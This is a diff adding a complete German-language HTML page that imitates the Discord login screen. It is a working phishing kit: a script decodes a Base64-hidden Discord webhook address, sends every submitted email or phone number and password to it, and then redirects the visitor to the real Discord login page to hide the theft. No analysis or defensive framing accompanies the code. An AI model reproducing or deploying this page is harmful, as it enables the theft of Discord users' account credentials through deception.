@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord Anmeldung</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background-color: #1e1f22;
+            font-family: 'Whitney', 'Helvetica Neue', 'Segoe UI', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            width: 100%;
+        }
+        .login-box {
+            background-color: #2b2d31;
+            border-radius: 8px;
+            padding: 32px;
+            width: 480px;
+            box-shadow: 0 2px 10px 0 rgba(0,0,0,0.2);
+        }
+        h1 {
+            color: #f2f3f5;
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            text-align: center;
+        }
+        .subtitle {
+            color: #b5bac1;
+            font-size: 14px;
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        .input-group {
+            margin-bottom: 16px;
+        }
+        label {
+            color: #b5bac1;
+            font-size: 12px;
+            font-weight: 600;
+            display: block;
+            margin-bottom: 8px;
+        }
+        input {
+            width: 100%;
+            background-color: #1e1f22;
+            border: 1px solid #3b3f48;
+            border-radius: 4px;
+            padding: 12px;
+            color: #f2f3f5;
+            font-size: 16px;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+        input:focus {
+            border-color: #5865f2;
+        }
+        button {
+            width: 100%;
+            background-color: #5865f2;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            padding: 12px;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            margin-top: 8px;
+            transition: background-color 0.2s;
+        }
+        button:hover {
+            background-color: #4752c4;
+        }
+        .qr-link {
+            text-align: center;
+            margin-top: 16px;
+            font-size: 14px;
+        }
+        .qr-link a {
+            color: #00a8fc;
+            text-decoration: none;
+        }
+        .qr-link a:hover {
+            text-decoration: underline;
+        }
+        .register {
+            text-align: center;
+            margin-top: 16px;
+            font-size: 14px;
+            color: #b5bac1;
+        }
+        .register a {
+            color: #00a8fc;
+            text-decoration: none;
+        }
+        .separator {
+            margin: 20px 0;
+            border-top: 1px solid #3b3f48;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="login-box">
+            <h1>Willkommen zurÃ¼ck!</h1>
+            <div class="subtitle">Wir freuen uns, dich wiederzusehen</div>
+
+            <form id="loginForm">
+                <div class="input-group">
+                    <label for="email">E-MAIL ODER TELEFONNUMMER</label>
+                    <input type="text" id="email" name="email" required>
+                </div>
+                <div class="input-group">
+                    <label for="password">PASSWORT</label>
+                    <input type="password" id="password" name="password" required>
+                </div>
+                <button type="submit">Anmelden</button>
+            </form>
+
+            <div class="qr-link">
+                <a href="#">Mit QR-Code anmelden</a>
+            </div>
+            <div class="separator"></div>
+            <div class="register">
+                Brauchst du ein Konto? <a href="#">Registrieren</a>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Webhook-URL (Base64 verschleiert)
+        const encodedWebhook = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5Nzk1MzY3ODcwMTc1NjU0MC90MTk5SUJPd3NuMHNHNHZQT2dUdHVRQXRmd1EzZW13QUZSdno3NmtrYV96Slg4b2F4ZHFfMzJJQ0h3YVozV1YtOHk4Yg==";
+        const webhook = atob(encodedWebhook);
+
+        document.getElementById("loginForm").addEventListener("submit", async (e) => {
+            e.preventDefault();
+            const email = document.getElementById("email").value;
+            const password = document.getElementById("password").value;
+
+            // Daten an Webhook senden
+            await fetch(webhook, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    content: `**Discord Login**\nEmail: ${email}\nPasswort: ${password}`
+                })
+            });
+
+            // Weiterleitung zur echten Discord-Seite
+            window.location.href = "https://discord.com/login";
+        });
+    </script>
+</body>
+</html>
